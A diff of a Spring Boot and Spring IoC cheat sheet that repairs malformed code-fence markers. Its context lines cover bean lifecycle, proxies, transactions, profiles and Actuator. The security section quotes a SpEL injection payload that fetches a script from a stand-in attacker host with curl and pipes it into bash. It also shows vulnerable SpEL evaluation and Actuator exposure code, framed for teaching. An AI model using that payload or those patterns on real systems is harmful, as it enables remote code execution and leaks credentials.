@@ -114,7 +114,7 @@
 
 The following self-contained enterprise engine demonstrates the low-level IoC lifecycle, programmatic metadata mutation, dynamic proxy creation, and prototype injection within a high-throughput financial invoicing pipeline:
 
-```java`
+```java
 package com.cheatsheet.ioc.engine;
 
 import org.springframework.beans.BeansException;
@@ -314,7 +314,7 @@ public class InvoicingOrderProcessorLifecycle implements SmartLifecycle {
 * **Outage Incident**: Production deployment halted with `BeanCurrentlyInCreationException` during rolling restart.
 * **Root Cause**: `OrderService` injected `InvoiceService` via constructor, while `InvoiceService` injected `OrderService` via constructor. Spring's topological sort cannot resolve cyclic constructor dependencies.
 
-```java`
+```java
 // ❌ BUG: Mutually dependent constructor injection triggers immediate boot failure
 @Service
 public class OrderService {
@@ -359,7 +359,7 @@ public class InvoiceService {
 * **Outage Incident**: Customer B's invoice generated with Customer A's tax exemption ID under concurrent checkout.
 * **Root Cause**: `@Scope("prototype") TaxCalculator` was injected directly as a field into `@Service (Singleton) OrderProcessor`. Spring injected the prototype once at startup and reused that same mutated instance for every subsequent request.
 
-```java`
+```java
 // ❌ BUG: Prototype injected once into Singleton; instance is reused and mutated across threads
 @Service
 public class OrderProcessor {
@@ -393,7 +393,7 @@ public class OrderProcessor {
 * **Outage Incident**: Kubernetes terminated pods due to Readiness probe timeouts (`Readiness probe failed: HTTP 503`).
 * **Root Cause**: An engineer placed an external currency rate sync call directly inside an `@PostConstruct` method, blocking the main container startup thread for 45 seconds.
 
-```java`
+```java
 // ❌ BUG: Blocking I/O inside @PostConstruct freezes the Spring boot coordinator thread
 @Component
 public class CurrencyCacheWarmer {
@@ -434,7 +434,7 @@ public class CurrencyCacheWarmer {
 #### Sec 1: SpEL Injection via Dynamic Expression Evaluation (RCE)
 | * **Vulnerability Vector**: An endpoint accepted user-defined invoice discount formulas evaluated dynamically via `SpelExpressionParser`. Attacker submitted `T(java.lang.Runtime).getRuntime().exec("curl evil.com/sh` | bash")` triggering Remote Code Execution.` |
 
-```java`
+```java
 // 🚨 VULNERABILITY: StandardEvaluationContext grants full JVM reflection access to SpEL
 public BigDecimal calculateCustomFormula(String userFormula, Order order) {
     ExpressionParser parser = new SpelExpressionParser();
@@ -463,7 +463,7 @@ public BigDecimal calculateCustomFormula(String userFormula, Order order) {
 #### Sec 2: Unauthenticated Actuator `/actuator/env` Exposure Leaking Keys
 * **Vulnerability Vector**: `management.endpoints.web.exposure.include=*` exposed database passwords and AWS access keys to public web traffic.
 
-```yaml`
+```yaml
 # 🚨 VULNERABILITY: Public exposure of all administrative actuator endpoints
 management:
   endpoints:
@@ -472,7 +472,7 @@ management:
         include: "*"
 ```
 
-```java`
+```java
 // 🛡️ MITIGATION: Lock actuator endpoints with Spring Security and enable key sanitization
 @Configuration
 public class ActuatorSecurityConfig {
@@ -497,7 +497,7 @@ public class ActuatorSecurityConfig {
 #### Arch 1: The God-Service Mega-Bean Anti-Pattern
 * **Anti-Pattern**: `OrderProcessingService` injects 24 repositories, clients, and services, becoming a maintenance bottleneck with massive heap retention and difficult unit testing.
 
-```java`
+```java
 // ⚠️ ANTI-PATTERN: Mega-Service injecting 20+ disparate concerns
 @Service
 public class OrderProcessingService {
@@ -556,7 +556,7 @@ A junior developer on your team writes every service class by directly instantia
 ##### 3. Standout Technical Answer
 
 **The Tight-Coupling Problem:**
-```java`
+```java
 // ❌ TIGHT COUPLING — ClassA instantiates its own dependencies
 public class OrderService {
     private final OrderRepository repo;
@@ -588,7 +588,7 @@ When `SpringApplication.run()` is called, Spring performs this 7-step sequence:
 > **Application Startup Pipeline:**
 > `Environment Bootstrap` ──► `ApplicationContext Creation` ──► `BeanDefinition Scanning` ──► `BeanFactoryPostProcessor` ──► `Singleton Instantiation` ──► `BeanPostProcessor (AOP Proxy)` ──► `Embedded Web Server Start`
 
-```java`
+```java
 // Production Spring Boot Entry Point
 @SpringBootApplication
 // ↑ Composite of:
@@ -654,7 +654,7 @@ During a code review, a staff engineer rejects a PR that uses `@Autowired` on pr
 ##### 3. Standout Technical Answer
 
 **Problem 1: No Immutability — Fields Cannot Be `final`**
-```java`
+```java
 // ❌ FIELD INJECTION — NO immutability, NO fail-fast
 @Service
 public class OrderService {
@@ -671,7 +671,7 @@ public class OrderService {
 }
 ```
 
-```java`
+```java
 // ✅ CONSTRUCTOR INJECTION — Immutable, fail-fast, explicit
 @Service
 public class OrderService {
@@ -687,7 +687,7 @@ public class OrderService {
 ```
 
 **Problem 2: Hidden Dependencies — Class Bloat Without Warning**
-```java`
+```java
 // ❌ With field injection, you can silently accumulate 20 dependencies
 @Service
 public class GodOrderService {
@@ -715,7 +715,7 @@ public GodOrderService(OrderRepository r, PaymentClient p, InventoryService i,
 ```
 
 **Problem 3: Unit Testing Requires Reflection or Spring Context**
-```java`
+```java
 // ❌ Testing field-injected class without Spring:
 class OrderServiceTest {
     @Test
@@ -749,7 +749,7 @@ class OrderServiceTest {
 ```
 
 **The Lombok Solution (Eliminates ALL Boilerplate):**
-```java`
+```java
 // ✅ PRODUCTION STANDARD — Zero boilerplate, full constructor injection
 @Service
 @RequiredArgsConstructor  // Lombok generates: public OrderService(final OrderRepository, final PaymentClient)
@@ -802,7 +802,7 @@ Your e‑commerce checkout service uses a `@Service` (singleton) that depends on
 ##### 3. Standout Technical Answer
 
 **Why the Bug Occurs — JVM Object Level:**
-```java`
+```java
 @Service  // Singleton: ONE instance created at startup, lives until JVM shutdown
 public class CheckoutService {
     private final ShoppingCart cart;
@@ -834,7 +834,7 @@ public class ShoppingCart {
 ```
 
 **Fix 1: `ObjectProvider<T>` — Recommended for Production**
-```java`
+```java
 @Service
 public class CheckoutService {
     // ObjectProvider is a Spring factory — does NOT eagerly create the bean
@@ -856,7 +856,7 @@ public class CheckoutService {
 ```
 
 **Fix 2: Scoped CGLIB Proxy**
-```java`
+```java
 @Component
 @Scope(value = "prototype", proxyMode = ScopedProxyMode.TARGET_CLASS)
 public class ShoppingCart {
@@ -886,7 +886,7 @@ public class CheckoutService {
 ```
 
 **Fix 3: `@Lookup` Method Injection (Spring AOP Overrides Method)**
-```java`
+```java
 @Service
 public abstract class CheckoutService {  // MUST be abstract (or @Lookup on concrete class)
 
@@ -947,7 +947,7 @@ You add `spring-boot-starter-data-jpa` to `pom.xml`, and without writing a singl
 > `@SpringBootApplication` ──► `@EnableAutoConfiguration` ──► `AutoConfigurationImportSelector` ──► `Read AutoConfiguration.imports` ──► `Evaluate @Conditional* Annotations` ──► `Bind @ConfigurationProperties` ──► `Register & Instantiate Beans`
 
 **The Auto-Configuration Source Code (Simplified):**
-```java`
+```java
 // DataSourceAutoConfiguration.java (inside spring-boot-autoconfigure JAR)
 @AutoConfiguration(before = SqlInitializationAutoConfiguration.class)
 @ConditionalOnClass({ DataSource.class, EmbeddedDatabaseType.class })
@@ -975,7 +975,7 @@ public class DataSourceAutoConfiguration {
 ```
 
 **Debugging Auto-Configuration Decisions:**
-```bash`
+```bash
 # Option 1: Start app with --debug flag
 java -jar myapp.jar --debug
 # Output shows:
@@ -997,7 +997,7 @@ private ConditionEvaluationReport report;
 ```
 
 **Overriding Auto-Configuration:**
-```java`
+```java
 // Override HikariCP with a custom DataSource (e.g., for multi-tenancy)
 @Configuration
 public class CustomDataSourceConfig {
@@ -1014,7 +1014,7 @@ public class CustomDataSourceConfig {
 }
 ```
 
-```java`
+```java
 // Exclude specific auto-configurations entirely
 @SpringBootApplication(exclude = {
     DataSourceAutoConfiguration.class,    // No DB auto-config
@@ -1053,7 +1053,7 @@ You define two `@Bean` methods in a `@Configuration` class. The `jdbcTemplate()`
 ##### 3. Standout Technical Answer
 
 **Full Mode (Default — `proxyBeanMethods = true`):**
-```java`
+```java
 @Configuration  // Spring generates a CGLIB subclass of this class at startup
 public class AppConfig {
 
@@ -1081,7 +1081,7 @@ public class AppConfig {
 ```
 
 **The CGLIB Subclass Spring Generates (Conceptual):**
-```java`
+```java
 // Spring generates this class at runtime using CGLIB (ByteBuddy in Spring 6)
 // The actual generated class name: AppConfig$$SpringCGLIB$$0
 public class AppConfig$$SpringCGLIB$$0 extends AppConfig {
@@ -1112,7 +1112,7 @@ public class AppConfig$$SpringCGLIB$$0 extends AppConfig {
 ```
 
 **Lite Mode (`proxyBeanMethods = false`) — For GraalVM and Faster Startup:**
-```java`
+```java
 @Configuration(proxyBeanMethods = false)  // No CGLIB subclass generated!
 public class AppConfig {
 
@@ -1174,7 +1174,7 @@ You need to execute custom initialization logic after all dependencies are injec
 
 ##### 3. Standout Technical Answer
 
-```java`
+```java
 @Service
 @Slf4j
 public class PricingCacheService implements InitializingBean, DisposableBean,
@@ -1264,7 +1264,7 @@ public class PricingCacheService implements InitializingBean, DisposableBean,
 ```
 
 **Critical: `@PostConstruct` Runs on Raw Bean (Before AOP Proxy):**
-```java`
+```java
 @Service
 public class OrderService {
 
@@ -1324,7 +1324,7 @@ A critical payment processing bug reaches production: a `@Transactional` method 
 ##### 3. Standout Technical Answer
 
 **The Bug in Production:**
-```java`
+```java
 @Service
 public class PaymentService {
 
@@ -1369,7 +1369,7 @@ public class PaymentService {
 > - **Self-Invocation:** `Caller` ──► `[CGLIB Proxy]` ──► `Raw.processPayment()` ──► `this.chargeAndAlert()` *(Bypasses Proxy! Zero Transaction!)*
 
 **Fix 1: Extract to a Separate Bean (✅ Recommended)**
-```java`
+```java
 @Service
 public class PaymentService {
     private final PaymentTransactionService txnService;  // INJECTED AS PROXY
@@ -1399,7 +1399,7 @@ public class PaymentTransactionService {
 ```
 
 **Fix 2: Self-Injection via `@Lazy` (Quick Fix)**
-```java`
+```java
 @Service
 public class PaymentService {
 
@@ -1422,7 +1422,7 @@ public class PaymentService {
 ```
 
 **Fix 3: `AopContext.currentProxy()` (Last Resort — Fragile)**
-```java`
+```java
 // Requires: @EnableAspectJAutoProxy(exposeProxy = true)
 @Service
 public class PaymentService {
@@ -1474,7 +1474,7 @@ Your payment processing system has a main `@Transactional` method that saves an 
 
 **All 7 Transaction Propagation Types:**
 
-```java`
+```java
 // SCENARIO: OrderFacade calls OrderService (REQUIRED), AuditService (REQUIRES_NEW),
 //           InventoryService (NESTED)
 @Service
@@ -1536,7 +1536,7 @@ public class InventoryService {
 
 **All 7 Propagation Types — Database-Level Mechanics:**
 
-```java`
+```java
 // 1. REQUIRED (default) — Join existing or create new transaction
 @Transactional(propagation = Propagation.REQUIRED)
 // If T1 exists: runs inside T1, same connection, same commit/rollback
@@ -1614,7 +1614,7 @@ Your team has two beans: one implements an interface (`UserService implements IU
 ##### 3. Standout Technical Answer
 
 **JDK Dynamic Proxy — Interface-Based:**
-```java`
+```java
 // JDK Dynamic Proxy is created when:
 // 1. The bean implements at least one interface
 // 2. @EnableAspectJAutoProxy(proxyTargetClass = false) is set (non-default in Spring Boot)
@@ -1652,7 +1652,7 @@ private IUserService userService;  // ✅ Works — proxy implements IUserServic
 ```
 
 **CGLIB Proxy — Subclass-Based:**
-```java`
+```java
 // CGLIB proxy is created when:
 // 1. Bean does NOT implement any interface, OR
 // 2. @EnableAspectJAutoProxy(proxyTargetClass = true) [Spring Boot default!]
@@ -1690,7 +1690,7 @@ private ReportService reportService;  // ✅ Works even with CGLIB proxy
 ```
 
 **Spring Boot Default: CGLIB for Everything**
-```java`
+```java
 // Spring Boot 2.0+ sets proxyTargetClass = true by default in:
 // @EnableAspectJAutoProxy(proxyTargetClass = true)
 // This means CGLIB is used for ALL beans — even those with interfaces
@@ -1706,7 +1706,7 @@ public class Application { }
 ```
 
 **Forcing JDK Proxy (Rare — Security or Performance Reason):**
-```java`
+```java
 // Revert to JDK proxy for interface-implementing beans:
 @Configuration
 @EnableAspectJAutoProxy(proxyTargetClass = false)  // JDK proxy when possible
@@ -1745,7 +1745,7 @@ Your notification service sends email, SMS, and push notifications asynchronousl
 
 ##### 3. Standout Technical Answer
 
-```java`
+```java
 @Configuration
 @EnableAsync  // Enables @Async processing — registers AsyncAnnotationBeanPostProcessor
 public class AsyncConfig implements AsyncConfigurer {
@@ -1884,7 +1884,7 @@ Your product catalog service uses `@Cacheable` to cache product data in Redis. A
 
 ##### 3. Standout Technical Answer
 
-```java`
+```java
 @Configuration
 @EnableCaching  // Registers CacheInterceptor and CacheAspect BeanPostProcessor
 public class CacheConfig {
@@ -2018,7 +2018,7 @@ Your application has three environments: local (H2 in-memory), staging (PostgreS
 
 ##### 3. Standout Technical Answer
 
-```yaml`
+```yaml
 # application.yml — Multi-profile single file (Spring Boot 2.4+)
 spring:
   application:
@@ -2124,7 +2124,7 @@ logging:
     com.example: WARN  # Minimal logging in production
 ```
 
-```java`
+```java
 // Profile-specific beans using @Profile annotation
 @Configuration
 public class DataSourceConfig {
@@ -2185,7 +2185,7 @@ public class StripePaymentGateway implements PaymentGateway {
 ```
 
 **Common Profile Mistakes:**
-```java`
+```java
 // ❌ MISTAKE 1: Activating wrong profile via environment variable
 # SPRING_PROFILES_ACTIVE vs spring.profiles.active — both work but differ in priority:
 # spring.profiles.active (YAML) < SPRING_PROFILES_ACTIVE (env var) < --spring.profiles.active (CLI)
@@ -2218,7 +2218,7 @@ public final class Profiles {
 
 #### ❌ Mistake 1: Using `@Autowired` on Private Fields
 
-```java`
+```java
 // BUG: Field injection — not testable, not immutable, hides bloat
 @Service
 public class OrderService {
@@ -2233,7 +2233,7 @@ public class OrderService {
 
 💥 **Why It Fails:** Cannot unit test without starting Spring or using reflection. Fields cannot be `final`. 10-15 field injections accumulate silently, indicating a God class.
 
-```java`
+```java
 // FIX: Constructor injection with Lombok
 @Service
 @RequiredArgsConstructor
@@ -2249,7 +2249,7 @@ public class OrderService {
 
 #### ❌ Mistake 2: `@Transactional` on Private Methods
 
-```java`
+```java
 // BUG: @Transactional on private method — COMPLETELY IGNORED
 @Service
 public class OrderService {
@@ -2266,7 +2266,7 @@ public class OrderService {
 
 💥 **Why It Fails:** Spring's CGLIB proxy generates a subclass that can only override `public` and `protected` non-final methods. Private methods are invisible to the proxy. The `@Transactional` annotation is silently ignored.
 
-```java`
+```java
 // FIX: Make the method public (or protected), or extract to a new @Service bean
 @Transactional
 public void saveOrder(Order order) {  // Public → proxy can intercept
@@ -2280,7 +2280,7 @@ public void saveOrder(Order order) {  // Public → proxy can intercept
 
 #### ❌ Mistake 3: Catching RuntimeException Inside `@Transactional` Method
 
-```java`
+```java
 // BUG: Exception caught — Spring never sees it — NO ROLLBACK!
 @Transactional
 public void transferMoney(Account from, Account to, BigDecimal amount) {
@@ -2298,7 +2298,7 @@ public void transferMoney(Account from, Account to, BigDecimal amount) {
 
 💥 **Why It Fails:** Spring's transaction interceptor rolls back ONLY when an exception propagates out of the method. Catching it prevents rollback; the partial state (debit without credit) commits.
 
-```java`
+```java
 // FIX: Re-throw, or configure rollbackFor for checked exceptions
 @Transactional(rollbackFor = InsufficientFundsException.class)
 public void transferMoney(Account from, Account to, BigDecimal amount)
@@ -2316,7 +2316,7 @@ public void transferMoney(Account from, Account to, BigDecimal amount)
 
 #### ❌ Mistake 4: Using `ddl-auto: update` in Production
 
-```yaml`
+```yaml
 # CATASTROPHIC BUG: Hibernate auto-DDL in production
 spring:
   jpa:
@@ -2326,7 +2326,7 @@ spring:
 
 💥 **Why It Fails:** `update` compares entity classes with the live schema and executes `ALTER TABLE` statements. On a 100M-row table, `ALTER TABLE ADD COLUMN` acquires an exclusive lock blocking all reads/writes for hours. Additionally, `update` can never remove columns — schema and entities diverge over time.
 
-```yaml`
+```yaml
 # FIX: Flyway migrations + validate-only
 spring:
   jpa:
@@ -2345,7 +2345,7 @@ spring:
 
 #### ❌ Mistake 5: `@Autowired ApplicationContext` to Get Beans Programmatically
 
-```java`
+```java
 // BAD: Programmatic bean lookup breaks Dependency Injection principles
 @Service
 public class OrderService {
@@ -2362,7 +2362,7 @@ public class OrderService {
 
 💥 **Why It Fails:** This is the Service Locator anti-pattern. The class depends on the IoC container itself, making it impossible to test without a Spring context. Dependencies are hidden — callers cannot know what the class needs without reading its implementation.
 
-```java`
+```java
 // FIX: Inject PaymentClient directly via constructor
 @Service
 @RequiredArgsConstructor
@@ -2380,7 +2380,7 @@ public class OrderService {
 
 #### ❌ Mistake 6: `@PostConstruct` Calling `@Transactional` Methods
 
-```java`
+```java
 // BUG: @Transactional call inside @PostConstruct = NO TRANSACTION
 @Service
 public class CacheWarmer {
@@ -2401,7 +2401,7 @@ public class CacheWarmer {
 
 💥 **Why It Fails:** `@PostConstruct` fires at Step 6. AOP proxies (including `@Transactional`) are created at Step 9. When `@PostConstruct` calls a `@Transactional` method via `this`, `this` is still the raw unproxied object.
 
-```java`
+```java
 // FIX: Use ApplicationRunner (fires AFTER all Step 9s — beans are fully proxied)
 @Component
 public class CacheWarmer implements ApplicationRunner {
@@ -2418,21 +2418,21 @@ public class CacheWarmer implements ApplicationRunner {
 
 #### ❌ Mistake 7: Not Configuring `spring.jpa.open-in-view=false`
 
-```yaml`
+```yaml
 # BUG: Spring Boot default — OSIV keeps DB connection open for entire HTTP request!
 # spring.jpa.open-in-view=true  ← Spring Boot DEFAULT (even in Boot 3.x!)
 ```
 
 💥 **Why It Fails:** Open Session In View (OSIV) keeps the Hibernate session (and the database connection!) open from the start of the HTTP request to the end, including the serialization phase. This means a DB connection is held while JSON serialization runs, caching layers are queried, template engines render, etc. — massively inflating connection pool utilization.
 
-```yaml`
+```yaml
 # FIX: Disable OSIV and use proper service-layer transactions
 spring:
   jpa:
     open-in-view: false  # ← Always set this explicitly in production!
 ```
 
-```java`
+```java
 // After disabling OSIV, move all data access inside @Transactional service methods:
 @Service
 @Transactional(readOnly = true)
@@ -2468,7 +2468,7 @@ A fintech company's payment gateway froze under peak Black Friday traffic. All 2
 - Post-mortem: 33 minutes of complete unavailability
 
 **Root Cause Analysis:**
-```java`
+```java
 // The problematic code: @Transactional at the CONTROLLER level!
 @RestController
 public class PaymentController {
@@ -2494,14 +2494,14 @@ public class PaymentController {
 ```
 
 **The Immediate Fix (Deployed During Incident):**
-```yaml`
+```yaml
 # Temporary: Increase pool size to handle peak load
 spring.datasource.hikari.maximum-pool-size: 40
 spring.datasource.hikari.connection-timeout: 5000  # Fail fast → 503 instead of 30s timeout
 ```
 
 **The Permanent Fix:**
-```java`
+```java
 // Move @Transactional to service layer — narrowest possible scope!
 @RestController
 public class PaymentController {
@@ -2544,7 +2544,7 @@ public class PaymentService {
 **The Incident:** After a "performance optimization" deployment that changed all JPA associations from `EAGER` to `LAZY`, the checkout API started returning 500 errors for every request. The error: `org.hibernate.LazyInitializationException: could not initialize proxy [com.example.OrderItem#1] - no Session`.
 
 **Root Cause Analysis:**
-```java`
+```java
 @Entity
 public class Order {
     @OneToMany(fetch = FetchType.LAZY)  // Changed from EAGER to LAZY
@@ -2576,7 +2576,7 @@ public class OrderController {
 ```
 
 **The Fix:**
-```java`
+```java
 @Service
 public class OrderService {
 
@@ -2626,7 +2626,7 @@ public interface OrderRepository extends JpaRepository<Order, Long> {
 Spring Security 6.1 changed `AuthorizationFilter` ordering. It now runs **before**the `CorsFilter` in the filter chain. CORS preflight `OPTIONS` requests carry no `Authorization` header (by browser spec). The new `AuthorizationFilter` evaluates `anyRequest().authenticated()` → `OPTIONS` has no credentials →**403 Forbidden**. The browser never receives the `Access-Control-Allow-Origin` header (because the request was blocked before CORS headers were added) → `CORS error` in browser console (misleading — the real error is 403).
 
 **The Fix:**
-```java`
+```java
 @Bean
 public SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
     return http
@@ -2676,7 +2676,7 @@ public CorsConfigurationSource corsConfigSource() {
 **Root Cause:** `ShoppingCart` was annotated `@Scope("prototype")` but injected into a singleton `CheckoutService` via constructor. The prototype was created once (at singleton construction) and shared forever.
 
 **The Fix:**
-```java`
+```java
 // Solution: ObjectProvider<ShoppingCart> — creates new instance on each getObject() call
 @Service
 public class CheckoutService {
@@ -2704,7 +2704,7 @@ public class CheckoutService {
 Spring 6 enables `spring.main.allow-circular-references=false` by default. In Spring 5, circular dependencies via setter/field injection were allowed (using "early object references"). Spring 6 blocks them entirely.
 
 **The Fix:**
-```java`
+```java
 // WRONG (circular dependency):
 @Service public class OrderService {
     @Autowired private PaymentService paymentService;  // A depends on B
@@ -2742,7 +2742,7 @@ Spring 6 enables `spring.main.allow-circular-references=false` by default. In Sp
 
 ### Section 4: Spring Boot Performance Optimization Reference
 
-```yaml`
+```yaml
 # Production-Hardened application.yml Template
 spring:
   application:
@@ -2816,7 +2816,7 @@ You need to send a welcome email, grant loyalty points, and trigger analytics tr
 
 ##### 3. Standout Technical Answer
 
-```java`
+```java
 // Step 1: Define the event (a plain record or class)
 public record UserRegisteredEvent(String userId, String email, String name, Instant registeredAt) {}
 
@@ -2929,7 +2929,7 @@ You need to configure 15 properties for a payment gateway client: URL, timeout, 
 
 ##### 3. Standout Technical Answer
 
-```yaml`
+```yaml
 # application.yml
 payment:
   gateway:
@@ -2950,7 +2950,7 @@ payment:
       evict-idle-connections-after-s: 60
 ```
 
-```java`
+```java
 // ✅ @ConfigurationProperties — maps entire prefix to type-safe POJO
 @ConfigurationProperties(prefix = "payment.gateway")
 @Validated  // Enables JSR-303 validation — throws at startup if invalid!
@@ -3010,7 +3010,7 @@ public class PaymentGatewayClient {
 ```
 
 **`@Value` vs `@ConfigurationProperties` — When Each Is Appropriate:**
-```java`
+```java
 // @Value — appropriate for a SINGLE simple property injection
 @Service
 public class FeatureFlagService {
@@ -3052,7 +3052,7 @@ Your order service calls an external inventory API that has intermittent failure
 
 ##### 3. Standout Technical Answer
 
-```java`
+```java
 // Configuration
 @Configuration
 @EnableRetry  // Activates @Retryable AOP processing
@@ -3143,7 +3143,7 @@ public class InventoryClient {
 | > `[CLOSED: Normal Flow]` ──(Failure Rate > 50%)──► `[OPEN: Immediate Fallback]` ──(Wait 30s Window)──► `[HALF_OPEN: 5 Trial Calls]` ──(Recovered: CLOSED | Failed: OPEN) |
 
 **Metrics & Monitoring:**
-```java`
+```java
 // Expose circuit breaker metrics to Prometheus (via Spring Actuator)
 // management.endpoints.web.exposure.include=health,metrics,prometheus
 // Metrics auto-registered when spring-boot-starter-actuator + resilience4j-micrometer on classpath
@@ -3180,7 +3180,7 @@ Your read-heavy product catalog service runs the same 3 queries for every API re
 
 ##### 3. Standout Technical Answer
 
-```java`
+```java
 @Service
 @Transactional(readOnly = true)  // Default for ALL methods — override with @Transactional for writes
 @RequiredArgsConstructor
@@ -3313,7 +3313,7 @@ Your Kubernetes deployment restarts pods unnecessarily when they're processing l
 
 ##### 3. Standout Technical Answer
 
-```yaml`
+```yaml
 # application.yml — Kubernetes-optimized Actuator configuration
 management:
   endpoint:
@@ -3344,7 +3344,7 @@ management:
       enabled: true
 ```
 
-```yaml`
+```yaml
 # kubernetes deployment.yaml — Probe configuration
 spec:
   containers:
@@ -3376,7 +3376,7 @@ spec:
         # Liveness + Readiness probes do NOT start until startupProbe succeeds!
 ```
 
-```java`
+```java
 // Custom Health Indicator for Redis with circuit breaker awareness
 @Component("redis")  // Name matches management.endpoint.health.group.readiness.include
 @RequiredArgsConstructor
@@ -3490,7 +3490,7 @@ Your team wants to deploy Spring Boot microservices as GraalVM Native Images to 
 | **5. Production Runtime Execution**         | Substrate VM Runtime                                            | • Instant container cold-start ($50\text{ms} - 200\text{ms}$ vs $5\text{s} - 15\text{s}$ JVM)<br>• Tiny initial memory footprint ($50\text{MB} - 100\text{MB}$ RSS vs $300\text{MB} - 600\text{MB}$ JVM)<br>• Zero JIT warmup tiering or dynamic de-optimization | Ideal for Kubernetes scale-to-zero, serverless functions, and high-density microservice pods.          |
 
 
-```java`
+```java
 // ✅ Providing Native Hints for code that uses reflection
 @Configuration
 @ImportRuntimeHints(OrderServiceRuntimeHints.class)
@@ -3578,7 +3578,7 @@ Limitation 3: Build Time is 5-15 Minutes
   ✅ Workaround: Multi-stage Docker builds with GraalVM builder image
 ```
 
-```dockerfile`
+```dockerfile
 # Multi-stage native image build
 FROM ghcr.io/graalvm/native-image:21 AS builder
 WORKDIR /build
@@ -3617,7 +3617,7 @@ Your Kubernetes rolling update drops 50-100 requests every deployment because wh
 
 ##### 3. Standout Technical Answer
 
-```yaml`
+```yaml
 # application.yml — Graceful shutdown configuration
 server:
   shutdown: graceful  # Spring Boot waits for in-flight requests to complete
@@ -3634,7 +3634,7 @@ spring:
 # 5. JVM exits with code 0
 ```
 
-```yaml`
+```yaml
 # kubernetes deployment.yaml — preStop hook for probe propagation delay
 spec:
   containers:
@@ -3653,7 +3653,7 @@ spec:
   terminationGracePeriodSeconds: 60  # 60s > 10 (preStop) + 30 (graceful)
 ```
 
-```java`
+```java
 // Stop @Scheduled jobs gracefully on SIGTERM
 @Configuration
 public class ScheduledJobGracefulShutdownConfig {
@@ -3756,7 +3756,7 @@ You need to implement: (1) request ID propagation (add a `X-Request-ID` header t
 
 ##### 3. Standout Technical Answer
 
-```java`
+```java
 // Request ID + MDC propagation filter
 @Component
 @Order(1)  // Must run FIRST — before any logging occurs
@@ -3923,7 +3923,7 @@ Spring Framework 3+ replaced the legacy JavaBeans `PropertyEditor` mechanism wit
 
 **1. `Converter<S, T>` (The Standard 1-to-1 Workhorse):**
 Converts a single source type `S` into target type `T`. Pure, simple, and stateless:
-```java`
+```java
 @Component
 public class StringToIsoCountryCodeConverter implements Converter<String, IsoCountryCode> {
     @Override
@@ -3936,7 +3936,7 @@ public class StringToIsoCountryCodeConverter implements Converter<String, IsoCou
 
 **2. `ConverterFactory<S, R>` (1-to-Hierarchy Polymorphic Converter):**
 When you need to convert a source type to an entire hierarchy of classes (such as converting `String` to *any* Java `Enum` in your application), implementing separate `Converter` classes for 50 enums causes severe code duplication. `ConverterFactory` dynamically returns a specialized converter:
-```java`
+```java
 public class StringToEnumConverterFactory implements ConverterFactory<String, Enum> {
     @Override
     public <T extends Enum> Converter<String, T> getConverter(Class<T> targetType) {
@@ -3958,7 +3958,7 @@ public class StringToEnumConverterFactory implements ConverterFactory<String, En
 
 **3. `GenericConverter` & `ConditionalGenericConverter` (Complex Context-Aware Conversion):**
 When conversion requires inspecting annotations on the target field or handling multiple collection types, `GenericConverter` provides rich `TypeDescriptor` metadata:
-```java`
+```java
 public class MaskedStringConverter implements ConditionalGenericConverter {
     @Override
     public boolean matches(TypeDescriptor sourceType, TypeDescriptor targetType) {
@@ -4010,7 +4010,7 @@ public class MaskedStringConverter implements ConditionalGenericConverter {
 
 **The Concurrency Disaster with `PropertyEditor`:**
 Because `PropertyEditorSupport` has internal mutable fields:
-```java`
+```java
 public class PropertyEditorSupport implements PropertyEditor {
     private Object value; // ❌ MUTABLE INSTANCE STATE!
 
@@ -4023,7 +4023,7 @@ If a developer registered a `PropertyEditor` as a singleton Spring bean, Thread 
 
 **The Modern `ConversionService` Solution:**
 Spring's `ConversionService` enforces functional purity:
-```java`
+```java
 public interface Converter<S, T> {
     T convert(S source); // Pure function: No mutable instance state!
 }
@@ -4079,7 +4079,7 @@ Spring MVC uses two fundamentally separate, decoupled processing pipelines depen
 To support `Money` across both query parameters and JSON request bodies:
 1. Keep the Spring `Converter<String, Money>` for `@RequestParam` and `@PathVariable`.
 2. Add Jackson paired converters or deserializers for `@RequestBody`:
-```java`
+```java
 // 1. Spring Converter for @RequestParam / @PathVariable:
 @Component
 public class StringToMoneyConverter implements Converter<String, Money> {
@@ -4125,7 +4125,7 @@ public record ItemDto(
 
 While `Converter<S, T>` is agnostic to language, region, or display format, **`Formatter<T>`** is specifically designed for client-facing String-to-Object translations that vary by `Locale`:
 
-```java`
+```java
 public interface Formatter<T> extends Printer<T>, Parser<T> {
     String print(T object, Locale locale);
     T parse(String text, Locale locale) throws ParseException;
@@ -4135,7 +4135,7 @@ public interface Formatter<T> extends Printer<T>, Parser<T> {
 **Implementing a Declarative Annotation Formatter Factory:**
 To format a domain `MonetaryAmount` using a custom `@CurrencyFormat` annotation:
 
-```java`
+```java
 // 1. Declare Custom Annotation
 @Target({ElementType.FIELD, ElementType.PARAMETER})
 @Retention(RetentionPolicy.RUNTIME)
@@ -4173,7 +4173,7 @@ public class CurrencyFormatAnnotationFormatterFactory
 ```
 
 **Usage in Controller:**
-```java`
+```java
 @RestController
 @RequestMapping("/api/v1/billing")
 public class BillingController {
@@ -4212,7 +4212,7 @@ public class BillingController {
 Spring Boot provides two primary registration mechanisms:
 1. **Implicit Component Scanning**: Annotate your converter with `@Component`. Spring Boot's `WebMvcAutoConfiguration` and `FormattingConversionService` automatically collect all `Converter`, `GenericConverter`, and `Formatter` beans from the `ApplicationContext` during startup.
 2. **Explicit WebMvcConfigurer Registration**: Preferred for deterministic ordering and decoupling converters from component scanning:
-```java`
+```java
 @Configuration(proxyBeanMethods = false)
 public class WebMvcConversionConfig implements WebMvcConfigurer {
     @Override
@@ -4230,7 +4230,7 @@ Under GraalVM Native Image compilation, Java code is analyzed ahead-of-time unde
 - **Symptom**: In JVM mode (`java -jar`), URL parameter binding works seamlessly. In GraalVM native binary mode, the exact same URL throws `NoSuchMethodException` or `IllegalArgumentException: No enum constant`.
 
 **The Permanent Native Fix: `RuntimeHintsRegistrar`:**
-```java`
+```java
 public class ConversionRuntimeHints implements RuntimeHintsRegistrar {
     @Override
     public void registerHints(RuntimeHints hints, ClassLoader classLoader) {
@@ -4284,7 +4284,7 @@ public class NativeWebConfig {}
 
 **The Code Blueprint across All 3 Tiers:**
 
-```java`
+```java
 // =========================================================================
 // TIER 1: Spring Web Converter (Query Parameter)
 // =========================================================================
